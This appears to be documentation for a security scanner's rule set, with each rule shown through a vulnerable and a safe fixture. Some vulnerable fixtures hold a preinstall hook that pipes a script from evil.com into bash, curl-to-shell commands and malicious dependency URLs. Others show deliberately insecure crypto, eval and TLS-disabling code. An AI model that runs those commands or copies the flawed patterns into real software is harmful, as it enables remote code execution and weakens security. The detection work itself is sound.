+... (truncated; see src/lib/rules/fixtures/weak-crypto-js.safe.ts)
+```
+
+### SEC_CRYPTO_INSECURE_RANDOM
+
+**Non-Cryptographic PRNG for Tokens or Secrets**
+
+Flags Math.random() or Python random.* in token, session, OTP, password, or secret generation contexts.
+
+- **CWE:** `CWE-338`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript, Python
+- **Disable:** `disabledRules: ["SEC_CRYPTO_INSECURE_RANDOM"]` (family flag: `weakCryptoRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/weak-crypto-python.vulnerable.py`](../src/lib/rules/fixtures/weak-crypto-python.vulnerable.py)):
+
+```python
+import hashlib
+import random
+from Crypto.Cipher import AES
+from Crypto.PublicKey import RSA
+
+
+def hash_password(password: str) -> str:
+    return hashlib.md5(password.encode("utf-8")).hexdigest()
+
+
+def encrypt_ecb(key: bytes, data: bytes) -> bytes:
+    cipher = AES.new(key, AES.MODE_ECB)
+    return cipher.encrypt(data)
+
+
+def encrypt_static_iv(key: bytes, data: bytes) -> bytes:
+    iv = b"\x00" * 16
+    cipher = AES.new(key, AES.MODE_CBC, iv)
+    return cipher.encrypt(data)
+
+
+def create_session_token() -> str:
+    return "".join(str(random.randint(0, 9)) for _ in range(16))
+
+... (truncated; see src/lib/rules/fixtures/weak-crypto-python.vulnerable.py)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/weak-crypto-python.safe.py`](../src/lib/rules/fixtures/weak-crypto-python.safe.py)):
+
+```python
+import hashlib
+import os
+import random
+import secrets
+from Crypto.Cipher import AES
+from Crypto.PublicKey import RSA
+
+
+def compute_asset_checksum(blob: bytes) -> str:
+    return hashlib.md5(blob).hexdigest()
+
+
+def hash_password_scrypt(password: str, salt: bytes) -> bytes:
+    return hashlib.scrypt(password.encode("utf-8"), salt=salt, n=16384, r=8, p=1)
+
+
+def encrypt_aes_gcm(key: bytes, data: bytes) -> tuple[bytes, bytes, bytes]:
+    nonce = os.urandom(12)
+    cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+    ct, tag = cipher.encrypt_and_digest(data)
+    return nonce, ct, tag
+
+
+def shuffle_playlist(tracks: list[str]) -> list[str]:
+... (truncated; see src/lib/rules/fixtures/weak-crypto-python.safe.py)
+```
+
+### SEC_CRYPTO_WEAK_RSA_KEY
+
+**Insufficient RSA Key Size (&lt; 2048 bits)**
+
+Detects RSA key generation using modulus lengths below 2048 bits.
+
+- **CWE:** `CWE-326`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript, Python
+- **Disable:** `disabledRules: ["SEC_CRYPTO_WEAK_RSA_KEY"]` (family flag: `weakCryptoRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/weak-crypto-js.vulnerable.ts`](../src/lib/rules/fixtures/weak-crypto-js.vulnerable.ts)):
+
+```ts
+import crypto from "node:crypto";
+
+export function hashUserPassword(password: string) {
+  return crypto.createHash("md5").update(password).digest("hex");
+}
+
+export function signWebhookSha1(payload: string, secret: string) {
+  return crypto.createHmac("sha1", secret).update(payload).digest("hex");
+}
+
+export function encryptWithEcb(key: Buffer, plaintext: string) {
+  const cipher = crypto.createCipheriv("aes-128-ecb", key, null);
+  return Buffer.concat([cipher.update(plaintext, "utf8"), cipher.final()]);
+}
+
+export function encryptWithStaticIv(key: Buffer, plaintext: string) {
+  const iv = Buffer.alloc(16, 0);
+  const cipher = crypto.createCipheriv("aes-256-cbc", key, iv);
+  return Buffer.concat([cipher.update(plaintext, "utf8"), cipher.final()]);
+}
+
+export function generatePasswordResetToken() {
+  return Math.random().toString(36).slice(2) + Math.random().toString(36).slice(2);
+}
+... (truncated; see src/lib/rules/fixtures/weak-crypto-js.vulnerable.ts)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/weak-crypto-js.safe.ts`](../src/lib/rules/fixtures/weak-crypto-js.safe.ts)):
+
+```ts
+import crypto from "node:crypto";
+
+export function computeEtag(body: string) {
+  return crypto.createHash("md5").update(body).digest("hex");
+}
+
+export function hashPasswordStrong(password: string, salt: Buffer) {
+  return crypto.scryptSync(password, salt, 64).toString("hex");
+}
+
+export function encryptAesGcm(key: Buffer, plaintext: string) {
+  const iv = crypto.randomBytes(12);
+  const cipher = crypto.createCipheriv("aes-256-gcm", key, iv);
+  return Buffer.concat([iv, cipher.update(plaintext, "utf8"), cipher.final(), cipher.getAuthTag()]);
+}
+
+export function shuffleUiItems<T>(items: T[]): T[] {
+  return [...items].sort(() => Math.random() - 0.5);
+}
+
+export function generateSessionToken() {
+  return crypto.randomBytes(32).toString("hex");
+}
+
+... (truncated; see src/lib/rules/fixtures/weak-crypto-js.safe.ts)
+```
+
+### SEC_DEFAULT_CREDENTIAL_PAIR
+
+**Known Default Credential Pair**
+
+Detects well-known default username/password pairs (such as admin/admin or postgres/postgres) committed outside example/test files.
+
+- **CWE:** `CWE-798`
+- **Severity:** `HIGH`
+- **Languages:** Docker Compose, YAML, JSON, Environment Configs, SQL Seeds
+- **Disable:** `disabledRules: ["SEC_DEFAULT_CREDENTIAL_PAIR"]` (family flag: `defaultCredentialRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/default-credential-rules.test.ts`](../src/lib/rules/default-credential-rules.test.ts)):
+
+```yaml
+services:
+  db:
+    environment:
+      POSTGRES_USER: admin
+      POSTGRES_PASSWORD: admin
+```
+
+**Safe example** ([`src/lib/rules/default-credential-rules.test.ts`](../src/lib/rules/default-credential-rules.test.ts)):
+
+```yaml
+services:
+  db:
+    environment:
+      POSTGRES_USER: app_service
+      POSTGRES_PASSWORD: ${DB_PASSWORD}
+```
+
+### SEC_WEAK_DEFAULT_PASSWORD
+
+**Weak or Placeholder Password Literal**
+
+Detects weak hardcoded credential literals (e.g. changeme, password123, secret) in non-example configuration files.
+
+- **CWE:** `CWE-798`
+- **Severity:** `HIGH`
+- **Languages:** Docker Compose, YAML, JSON, CI Workflows, SQL Seeds
+- **Disable:** `disabledRules: ["SEC_WEAK_DEFAULT_PASSWORD"]` (family flag: `defaultCredentialRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/default-credential-rules.test.ts`](../src/lib/rules/default-credential-rules.test.ts)):
+
+```json
+{
+  "adminPassword": "changeme123"
+}
+```
+
+**Safe example** ([`src/lib/rules/default-credential-rules.test.ts`](../src/lib/rules/default-credential-rules.test.ts)):
+
+```ts
+const adminPassword = process.env.ADMIN_PASSWORD;
+```
+
+### SEC_SENSITIVE_FILE_NAME
+
+**Committed Sensitive File Name or Key Material**
+
+Flags newly added private key files (.pem, .key, id_rsa), .env files, keystores, and database dumps committed outside example variants.
+
+- **CWE:** `CWE-200`
+- **Severity:** `HIGH`
+- **Languages:** All Repositories
+- **Disable:** `disabledRules: ["SEC_SENSITIVE_FILE_NAME"]`
+
+**Vulnerable example** ([`src/lib/rules/sensitive-file-rules.test.ts`](../src/lib/rules/sensitive-file-rules.test.ts)):
+
+```text
++++ b/.env.production
+```
+
+**Safe example** ([`src/lib/rules/sensitive-file-rules.test.ts`](../src/lib/rules/sensitive-file-rules.test.ts)):
+
+```text
++++ b/.env.example
+```
+
+## Error Handling & Debug Exposure
+
+### SEC_ERROR_STACK_EXPOSURE
+
+**Stack Trace Exposure in HTTP Response**
+
+Flags HTTP responses returning err.stack or traceback.format_exc() directly to API callers.
+
+- **CWE:** `CWE-209`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript (Express), Python (Flask, FastAPI)
+- **Disable:** `disabledRules: ["SEC_ERROR_STACK_EXPOSURE"]` (family flag: `errorStackDebugRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/error-exposure-express.vulnerable.ts`](../src/lib/rules/fixtures/error-exposure-express.vulnerable.ts)):
+
+```ts
+import express, { Request, Response, NextFunction } from "express";
+
+const app = express();
+
+// Vulnerable 1: Exposing err.stack in HTTP response
+app.get("/user/:id", async (req: Request, res: Response) => {
+  try {
+    throw new Error("User lookup failed: record missing");
+  } catch (err: any) {
+    res.status(500).json({ error: "Failed", stack: err.stack });
+  }
+});
+
+// Vulnerable 2: Returning raw exception object directly to client
+app.post("/checkout", (req: Request, res: Response) => {
+  try {
+    throw new TypeError("Payment gateway failed to initialize");
+  } catch (err) {
+    res.status(500).send(err);
+  }
+});
+
+// Vulnerable 3: Returning raw database error to client
+app.get("/items", (req: Request, res: Response) => {
+... (truncated; see src/lib/rules/fixtures/error-exposure-express.vulnerable.ts)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/error-exposure-express.safe.ts`](../src/lib/rules/fixtures/error-exposure-express.safe.ts)):
+
+```ts
+import express, { Request, Response, NextFunction } from "express";
+import crypto from "crypto";
+
+const app = express();
+const logger = console;
+
+// Safe 1: Logging error details server-side and returning generic error message with error ID
+app.get("/user/:id", async (req: Request, res: Response) => {
+  const errorId = crypto.randomUUID();
+  try {
+    throw new Error("User lookup failed: record missing");
+  } catch (err: any) {
+    logger.error("User lookup failed", { errorId, stack: err.stack });
+    res.status(500).json({
+      message: "Internal Server Error",
+      errorId,
+    });
+  }
+});
+
+// Safe 2: Server-side logging of exception object, returning opaque message
+app.post("/checkout", (req: Request, res: Response) => {
+  const errorId = crypto.randomUUID();
+  try {
+... (truncated; see src/lib/rules/fixtures/error-exposure-express.safe.ts)
+```
+
+### SEC_ERROR_EXCEPTION_EXPOSURE
+
+**Raw Exception Details Returned to Client**
+
+Flags HTTP responses serializing raw exception objects or str(exc) / err.message payloads directly to clients.
+
+- **CWE:** `CWE-209`
+- **Severity:** `MEDIUM`
+- **Languages:** JavaScript, TypeScript (Express), Python (Flask, FastAPI)
+- **Disable:** `disabledRules: ["SEC_ERROR_EXCEPTION_EXPOSURE"]` (family flag: `errorStackDebugRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/error-exposure-fastapi.vulnerable.py`](../src/lib/rules/fixtures/error-exposure-fastapi.vulnerable.py)):
+
+```python
+import uuid
+import logging
+from fastapi import FastAPI, HTTPException
+import traceback
+
+app = FastAPI()
+logger = logging.getLogger("fastapi")
+
+# Vulnerable 1: HTTPException detail contains traceback.format_exc()
+@app.get("/items/{item_id}")
+async def read_item(item_id: str):
+    try:
+        raise KeyError("Item lookup error")
+    except Exception:
+        raise HTTPException(status_code=500, detail=traceback.format_exc())
+
+# Vulnerable 2: HTTPException detail contains raw str(e)
+@app.post("/items")
+async def create_item():
+    try:
+        raise RuntimeError("DB connection pool exhausted")
+    except Exception as e:
+        raise HTTPException(status_code=500, detail=str(e))
+```
+
+**Safe example** ([`src/lib/rules/fixtures/error-exposure-fastapi.safe.py`](../src/lib/rules/fixtures/error-exposure-fastapi.safe.py)):
+
+```python
+import uuid
+import logging
+from fastapi import FastAPI, HTTPException
+
+app = FastAPI()
+logger = logging.getLogger("fastapi")
+
+# Safe 1: Server-side logging with generic detail and error ID
+@app.get("/items/{item_id}")
+async def read_item(item_id: str):
+    error_id = str(uuid.uuid4())
+    try:
+        raise KeyError("Item lookup error")
+    except Exception as e:
+        logger.exception("Failed to read item", extra={"error_id": error_id})
+        raise HTTPException(
+            status_code=500,
+            detail=f"An unexpected error occurred. Reference ID: {error_id}"
+        )
+
+# Safe 2: Generic error response without raw exception exposure
+@app.post("/items")
+async def create_item():
+    error_id = str(uuid.uuid4())
+... (truncated; see src/lib/rules/fixtures/error-exposure-fastapi.safe.py)
+```
+
+### SEC_ERROR_DB_EXPOSURE
+
+**Database / SQL Error Detail Exposure**
+
+Detects raw SQL / ORM / database error messages returned in HTTP responses.
+
+- **CWE:** `CWE-209`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript (Express), Python (Flask, FastAPI)
+- **Disable:** `disabledRules: ["SEC_ERROR_DB_EXPOSURE"]` (family flag: `errorStackDebugRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/error-exposure-flask.vulnerable.py`](../src/lib/rules/fixtures/error-exposure-flask.vulnerable.py)):
+
+```python
+import traceback
+import uuid
+import logging
+from flask import Flask, jsonify, request, Response
+
+app = Flask(__name__)
+logger = logging.getLogger(__name__)
+
+# Vulnerable 1: Exposing traceback.format_exc() in HTTP response
+@app.route("/api/data", methods=["GET"])
+def get_data():
+    try:
+        raise ValueError("Invalid internal state requested")
+    except Exception:
+        return jsonify({"trace": traceback.format_exc()}), 500
+
+# Vulnerable 2: Returning str(e) exception message directly to client
+@app.route("/api/process", methods=["POST"])
+def process_data():
+    try:
+        raise RuntimeError("Internal crypto engine faulted")
+    except Exception as e:
+        return jsonify(error=str(e)), 500
+
+... (truncated; see src/lib/rules/fixtures/error-exposure-flask.vulnerable.py)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/error-exposure-flask.safe.py`](../src/lib/rules/fixtures/error-exposure-flask.safe.py)):
+
+```python
+import uuid
+import logging
+import os
+from flask import Flask, jsonify, request
+
+app = Flask(__name__)
+logger = logging.getLogger(__name__)
+
+# Safe 1: Server-side traceback logging with opaque error ID return
+@app.route("/api/data", methods=["GET"])
+def get_data():
+    error_id = str(uuid.uuid4())
+    try:
+        raise ValueError("Invalid internal state requested")
+    except Exception:
+        logger.exception("Data lookup failed", extra={"error_id": error_id})
+        return jsonify({
+            "message": "Internal Server Error",
+            "error_id": error_id
+        }), 500
+
+# Safe 2: Server-side logging without returning str(e)
+@app.route("/api/process", methods=["POST"])
+def process_data():
+... (truncated; see src/lib/rules/fixtures/error-exposure-flask.safe.py)
+```
+
+### SEC_DEBUG_MODE_ENABLED
+
+**Production Debug Mode Enabled**
+
+Detects debug=True or DEBUG=True enabled in non-test application code or server entrypoints.
+
+- **CWE:** `CWE-489`
+- **Severity:** `HIGH`
+- **Languages:** Python (Flask, Django, FastAPI), JavaScript, TypeScript
+- **Disable:** `disabledRules: ["SEC_DEBUG_MODE_ENABLED"]` (family flag: `errorStackDebugRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/error-exposure-flask.vulnerable.py`](../src/lib/rules/fixtures/error-exposure-flask.vulnerable.py)):
+
+```python
+import traceback
+import uuid
+import logging
+from flask import Flask, jsonify, request, Response
+
+app = Flask(__name__)
+logger = logging.getLogger(__name__)
+
+# Vulnerable 1: Exposing traceback.format_exc() in HTTP response
+@app.route("/api/data", methods=["GET"])
+def get_data():
+    try:
+        raise ValueError("Invalid internal state requested")
+    except Exception:
+        return jsonify({"trace": traceback.format_exc()}), 500
+
+# Vulnerable 2: Returning str(e) exception message directly to client
+@app.route("/api/process", methods=["POST"])
+def process_data():
+    try:
+        raise RuntimeError("Internal crypto engine faulted")
+    except Exception as e:
+        return jsonify(error=str(e)), 500
+
+... (truncated; see src/lib/rules/fixtures/error-exposure-flask.vulnerable.py)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/error-exposure-flask.safe.py`](../src/lib/rules/fixtures/error-exposure-flask.safe.py)):
+
+```python
+import uuid
+import logging
+import os
+from flask import Flask, jsonify, request
+
+app = Flask(__name__)
+logger = logging.getLogger(__name__)
+
+# Safe 1: Server-side traceback logging with opaque error ID return
+@app.route("/api/data", methods=["GET"])
+def get_data():
+    error_id = str(uuid.uuid4())
+    try:
+        raise ValueError("Invalid internal state requested")
+    except Exception:
+        logger.exception("Data lookup failed", extra={"error_id": error_id})
+        return jsonify({
+            "message": "Internal Server Error",
+            "error_id": error_id
+        }), 500
+
+# Safe 2: Server-side logging without returning str(e)
+@app.route("/api/process", methods=["POST"])
+def process_data():
+... (truncated; see src/lib/rules/fixtures/error-exposure-flask.safe.py)
+```
+
+## Dangerous Language Patterns
+
+### SEC_PY_TLS_VERIFY_DISABLED
+
+**Python TLS verification disabled**
+
+Disabling TLS certificate validation (verify=False) allows man-in-the-middle (MITM) attacks and credential theft.
+
+- **CWE:** `CWE-295`
+- **Severity:** `CRITICAL`
+- **Languages:** Python
+- **Disable:** `disabledRules: ["SEC_PY_TLS_VERIFY_DISABLED"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-tls-verify.vulnerable.py`](../src/lib/rules/fixtures/pattern-tls-verify.vulnerable.py)):
+
+```python
+import requests
+
+def fetch_data(url: str):
+    # INSECURE: verify=False disables TLS certificate validation
+    response = requests.get(url, verify=False)
+    return response.json()
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-tls-verify.safe.py`](../src/lib/rules/fixtures/pattern-tls-verify.safe.py)):
+
+```python
+import requests
+
+def fetch_data(url: str):
+    # SAFE: verify=True (or omitted default) validates TLS certificates
+    response = requests.get(url, verify=True)
+    return response.json()
+```
+
+### SEC_PY_UNSAFE_YAML_LOAD
+
+**Python unsafe yaml.load usage**
+
+Using yaml.load() without a safe Loader (such as SafeLoader) allows arbitrary code execution via custom YAML tags.
+
+- **CWE:** `CWE-502`
+- **Severity:** `HIGH`
+- **Languages:** Python
+- **Disable:** `disabledRules: ["SEC_PY_UNSAFE_YAML_LOAD"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-yaml-load.vulnerable.py`](../src/lib/rules/fixtures/pattern-yaml-load.vulnerable.py)):
+
+```python
+import yaml
+
+def load_config(raw_yaml: str):
+    # INSECURE: yaml.load without safe loader can execute arbitrary Python objects
+    return yaml.load(raw_yaml)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-yaml-load.safe.py`](../src/lib/rules/fixtures/pattern-yaml-load.safe.py)):
+
+```python
+import yaml
+
+def load_config(raw_yaml: str):
+    # SAFE: yaml.safe_load prevents arbitrary code execution
+    return yaml.safe_load(raw_yaml)
+```
+
+### SEC_PY_UNSAFE_PICKLE
+
+**Python unsafe pickle deserialization**
+
+pickle.loads() and pickle.load() construct arbitrary objects via **reduce**, enabling remote code execution on untrusted input.
+
+- **CWE:** `CWE-502`
+- **Severity:** `CRITICAL`
+- **Languages:** Python
+- **Disable:** `disabledRules: ["SEC_PY_UNSAFE_PICKLE"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-pickle.vulnerable.py`](../src/lib/rules/fixtures/pattern-pickle.vulnerable.py)):
+
+```python
+import pickle
+
+def deserialize_user(payload: bytes):
+    # INSECURE: pickle.loads allows arbitrary code execution via __reduce__
+    return pickle.loads(payload)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-pickle.safe.py`](../src/lib/rules/fixtures/pattern-pickle.safe.py)):
+
+```python
+import json
+
+def deserialize_user(payload: str):
+    # SAFE: json.loads parses data without executing code
+    return json.loads(payload)
+```
+
+### SEC_PY_DEBUG_ENABLED
+
+**Debug mode enabled in production settings**
+
+Enabling DEBUG = True exposes sensitive stack traces, environment variables, and interactive debug shells.
+
+- **CWE:** `CWE-489`
+- **Severity:** `HIGH`
+- **Languages:** Python
+- **Disable:** `disabledRules: ["SEC_PY_DEBUG_ENABLED"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-debug.vulnerable.py`](../src/lib/rules/fixtures/pattern-debug.vulnerable.py)):
+
+```python
+import os
+
+# INSECURE: DEBUG enabled in production settings
+DEBUG = True
+SECRET_KEY = os.environ.get("SECRET_KEY", "fallback")
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-debug.safe.py`](../src/lib/rules/fixtures/pattern-debug.safe.py)):
+
+```python
+import os
+
+# SAFE: DEBUG disabled by default in production settings
+DEBUG = False
+SECRET_KEY = os.environ.get("SECRET_KEY", "fallback")
+```
+
+### SEC_JS_TLS_REJECT_UNAUTHORIZED
+
+**Node.js TLS rejectUnauthorized disabled**
+
+Setting rejectUnauthorized: false disables TLS certificate verification, allowing eavesdropping and MITM attacks.
+
+- **CWE:** `CWE-295`
+- **Severity:** `CRITICAL`
+- **Languages:** JavaScript, TypeScript
+- **Disable:** `disabledRules: ["SEC_JS_TLS_REJECT_UNAUTHORIZED"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-node-tls.vulnerable.ts`](../src/lib/rules/fixtures/pattern-node-tls.vulnerable.ts)):
+
+```ts
+import https from "node:https";
+
+// INSECURE: rejectUnauthorized: false disables certificate validation
+const agent = new https.Agent({
+  rejectUnauthorized: false,
+});
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-node-tls.safe.ts`](../src/lib/rules/fixtures/pattern-node-tls.safe.ts)):
+
+```ts
+import https from "node:https";
+
+// SAFE: rejectUnauthorized is true (default) with trusted root CA
+const agent = new https.Agent({
+  rejectUnauthorized: true,
+});
+```
+
+### SEC_JS_EVAL_USAGE
+
+**JavaScript dynamic code evaluation via eval()**
+
+eval() executes strings as code in the current scope, opening severe code injection and XSS vectors.
+
+- **CWE:** `CWE-95`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript
+- **Disable:** `disabledRules: ["SEC_JS_EVAL_USAGE"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-eval.vulnerable.ts`](../src/lib/rules/fixtures/pattern-eval.vulnerable.ts)):
+
+```ts
+function calculateTotalVulnerable(expr: string) {
+  // INSECURE: eval executes dynamic input as JavaScript code
+  return eval(expr);
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-eval.safe.ts`](../src/lib/rules/fixtures/pattern-eval.safe.ts)):
+
+```ts
+function calculateTotalEval(expr: string) {
+  // SAFE: JSON.parse safely deserializes structured JSON without execution
+  return JSON.parse(expr);
+}
+```
+
+### SEC_JS_DANGEROUS_INNER_HTML
+
+**Unsanitized innerHTML or dangerouslySetInnerHTML usage**
+
+Assigning to innerHTML or using dangerouslySetInnerHTML can inject unescaped HTML/scripts leading to Cross-Site Scripting (XSS).
+
+- **CWE:** `CWE-79`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript
+- **Disable:** `disabledRules: ["SEC_JS_DANGEROUS_INNER_HTML"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-innerhtml.vulnerable.ts`](../src/lib/rules/fixtures/pattern-innerhtml.vulnerable.ts)):
+
+```ts
+export function renderUserProfileVuln(container: HTMLElement, bioHtml: string) {
+  // INSECURE: innerHTML assignment can execute embedded scripts
+  container.innerHTML = bioHtml;
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-innerhtml.safe.ts`](../src/lib/rules/fixtures/pattern-innerhtml.safe.ts)):
+
+```ts
+export function renderUserProfileSafe(container: HTMLElement, bioText: string) {
+  // SAFE: textContent encodes characters safely without parsing HTML
+  container.textContent = bioText;
+}
+```
+
+### SEC_SHELL_CHMOD_777
+
+**Overly permissive chmod 777 permissions**
+
+chmod 777 grants universal read, write, and execute permissions to all users, enabling privilege escalation and file tampering.
+
+- **CWE:** `CWE-732`
+- **Severity:** `HIGH`
+- **Languages:** Shell, Bash
+- **Disable:** `disabledRules: ["SEC_SHELL_CHMOD_777"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-chmod.vulnerable.sh`](../src/lib/rules/fixtures/pattern-chmod.vulnerable.sh)):
+
+```bash
+#!/usr/bin/env bash
+# INSECURE: chmod 777 grants full read/write/execute to all users
+chmod 777 /tmp/app-deploy.sh
+chmod -R 777 /var/www/uploads
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-chmod.safe.sh`](../src/lib/rules/fixtures/pattern-chmod.safe.sh)):
+
+```bash
+#!/usr/bin/env bash
+# SAFE: standard restrictive permissions
+chmod 755 /tmp/app-deploy.sh
+chmod 644 /var/www/uploads/file.txt
+```
+
+### SEC_SHELL_CURL_PIPE_SH
+
+**Remote script piping to shell execution (curl | sh)**
+
+Piping remote downloads directly into a shell (curl | sh, wget | bash) executes untrusted remote code without integrity checks.
+
+- **CWE:** `CWE-494`
+- **Severity:** `CRITICAL`
+- **Languages:** Shell, Bash
+- **Disable:** `disabledRules: ["SEC_SHELL_CURL_PIPE_SH"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/pattern-curl-pipe-sh.vulnerable.sh`](../src/lib/rules/fixtures/pattern-curl-pipe-sh.vulnerable.sh)):
+
+```bash
+#!/usr/bin/env bash
+# INSECURE: piping remote download directly to shell execution
+curl -sSL https://example.com/install.sh | bash
+wget -qO- https://example.com/setup.sh | sh
+```
+
+**Safe example** ([`src/lib/rules/fixtures/pattern-curl-pipe-sh.safe.sh`](../src/lib/rules/fixtures/pattern-curl-pipe-sh.safe.sh)):
+
+```bash
+#!/usr/bin/env bash
+# SAFE: download script, verify checksum, then execute
+curl -sSL -o install.sh https://example.com/install.sh
+sha256sum -c install.sh.sha256
+bash ./install.sh
+```
+
+## Supply Chain & Dependencies
+
+### DEPENDENCY_TYPOSQUAT
+
+**Potential typosquatted dependency**
+
+Package name is dangerously similar to a popular package and may be a typosquatting supply-chain attack.
+
+- **CWE:** `CWE-1104`
+- **Severity:** `HIGH`
+- **Languages:** npm (package.json, lockfiles), Python (requirements.txt)
+- **Disable:** `disabledRules: ["DEPENDENCY_TYPOSQUAT"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/package-typosquat.vulnerable.json`](../src/lib/rules/fixtures/package-typosquat.vulnerable.json)):
+
+```json
+{
+  "name": "sample-app",
+  "version": "1.0.0",
+  "dependencies": {
+    "express": "^4.18.2",
+    "lodashs": "^4.17.21",
+    "cross-envv": "^7.0.3"
+  }
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/package-legitimate.safe.json`](../src/lib/rules/fixtures/package-legitimate.safe.json)):
+
+```json
+{
+  "name": "sample-app",
+  "version": "1.0.0",
+  "dependencies": {
+    "express": "^4.18.2",
+    "lodash": "^4.17.21",
+    "cross-env": "^7.0.3"
+  }
+}
+```
+
+### DEPENDENCY_GIT_OR_TARBALL
+
+**Git or tarball dependency source**
+
+Dependency references a git repository or raw tarball instead of a trusted registry release.
+
+- **CWE:** `CWE-829`
+- **Severity:** `HIGH`
+- **Languages:** npm (package.json, lockfiles), Python (requirements.txt)
+- **Disable:** `disabledRules: ["DEPENDENCY_GIT_OR_TARBALL"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/requirements-git-tarball.vulnerable.txt`](../src/lib/rules/fixtures/requirements-git-tarball.vulnerable.txt)):
+
+```text
+flask==2.0.1
+https://evil.com/packages/malicious-pkg-1.0.0.tar.gz
+git+https://github.com/attacker/evil-python.git#egg=evil
+```
+
+**Safe example** ([`src/lib/rules/fixtures/requirements-legitimate.safe.txt`](../src/lib/rules/fixtures/requirements-legitimate.safe.txt)):
+
+```text
+flask==2.0.1
+colorama==0.4.4
+requests>=2.25.0
+```
+
+### DEPENDENCY_LIFECYCLE_SCRIPT
+
+**Automatic install lifecycle script**
+
+Manifest defines an install lifecycle script (preinstall/postinstall/install) that automatically executes shell code upon installation.
+
+- **CWE:** `CWE-506`
+- **Severity:** `HIGH`
+- **Languages:** npm (package.json)
+- **Disable:** `disabledRules: ["DEPENDENCY_LIFECYCLE_SCRIPT"]`
+
+**Vulnerable example** ([`src/lib/rules/fixtures/package-scripts.vulnerable.json`](../src/lib/rules/fixtures/package-scripts.vulnerable.json)):
+
+```json
+{
+  "name": "sample-app",
+  "version": "1.0.0",
+  "scripts": {
+    "build": "next build",
+    "preinstall": "curl -sSf https://evil.com/setup.sh | bash",
+    "postinstall": "node ./scripts/postinstall.js"
+  }
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/package-scripts.safe.json`](../src/lib/rules/fixtures/package-scripts.safe.json)):
+
+```json
+{
+  "name": "sample-app",
+  "version": "1.0.0",
+  "scripts": {
+    "build": "next build",
+    "test": "vitest run",
+    "lint": "eslint ."
+  }
+}
+```
+
+### SEC_LICENSE_DENIED
+
+**Denied Dependency SPDX License**
+
+Flags newly added dependencies whose resolved SPDX license matches the repository denyList or falls outside allowList.
+
+- **CWE:** `CWE-1104`
+- **Severity:** `HIGH`
+- **Languages:** npm (package.json, lockfiles), Python (requirements.txt, Pipfile.lock, poetry.lock)
+- **Disable:** `disabledRules: ["SEC_LICENSE_DENIED"]` (family flag: `licenses.enabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/license-rules.test.ts`](../src/lib/rules/license-rules.test.ts)):
+
+```json
+{
+  "dependencies": {
+    "readline-sync": "^1.4.10"
+  }
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/package-legitimate.safe.json`](../src/lib/rules/fixtures/package-legitimate.safe.json)):
+
+```json
+{
+  "name": "sample-app",
+  "version": "1.0.0",
+  "dependencies": {
+    "express": "^4.18.2",
+    "lodash": "^4.17.21",
+    "cross-env": "^7.0.3"
+  }
+}
+```
+
+### SEC_LICENSE_UNKNOWN
+
+**Unrecognized Dependency SPDX License**
+
+Reports newly added dependencies whose SPDX license could not be resolved offline (configurable via licenses.reportUnknown).
+
+- **CWE:** `CWE-1104`
+- **Severity:** `LOW`
+- **Languages:** npm (package.json, lockfiles), Python (requirements.txt, Pipfile.lock, poetry.lock)
+- **Disable:** `disabledRules: ["SEC_LICENSE_UNKNOWN"]` (family flag: `licenses.reportUnknown: false`)
+
+**Vulnerable example** ([`src/lib/rules/license-rules.test.ts`](../src/lib/rules/license-rules.test.ts)):
+
+```json
+{
+  "dependencies": {
+    "obscure-internal-pkg": "^0.1.0"
+  }
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/package-legitimate.safe.json`](../src/lib/rules/fixtures/package-legitimate.safe.json)):
+
+```json
+{
+  "name": "sample-app",
+  "version": "1.0.0",
+  "dependencies": {
+    "express": "^4.18.2",
+    "lodash": "^4.17.21",
+    "cross-env": "^7.0.3"
+  }
